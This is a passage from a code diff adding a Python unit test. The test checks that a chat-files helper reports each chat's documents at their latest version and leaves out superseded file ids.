+            self.assertIn("unknown argument", unknown["refused"])
+
+    def test_a_turn_is_told_its_chats_files_at_their_latest_version(self):
+        from operator_api import file_build
+        f = lambda n: "/api/instruct/files/f_" + str(n).zfill(24)   # noqa: E731
+        seen = []
+
+        class Backend:
+            def _sp_chat_details(self, reader, artifact_id):
+                seen.append((reader.key, artifact_id))
+                return [   # newest first, as the work log reads them
+                    {"documents": [{"name": "Growth.html", "kind": "html", "size": 9,
+                                    "download_url": f(3), "versions": [{"download_url": f(1)}]}]},
+                    {"documents": []},
+                    {"documents": [{"name": "growth.html", "kind": "html", "size": 8,
+                                    "download_url": f(1)},
+                                   {"name": "rows.csv", "kind": "csv", "size": 2,
+                                    "download_url": f(2)}]}]
+        files = file_build.chat_files(Backend(), Reader(), "c1")
+        self.assertEqual(seen, [("ana", "chat:c1")])
+        self.assertEqual([(x["name"], x["file"]) for x in files],
+                         [("rows.csv", "file:f_" + "2".zfill(24)),
+                          ("Growth.html", "file:f_" + "3".zfill(24))])
+        line = file_build.chat_files_line(files)[0]
+        self.assertIn("Growth.html (file:f_" + "3".zfill(24) + ")", line)
+        self.assertNotIn("f_" + "1".zfill(24), line)
+        self.assertEqual(file_build.chat_files(object(), Reader(), "c1"), [])
+
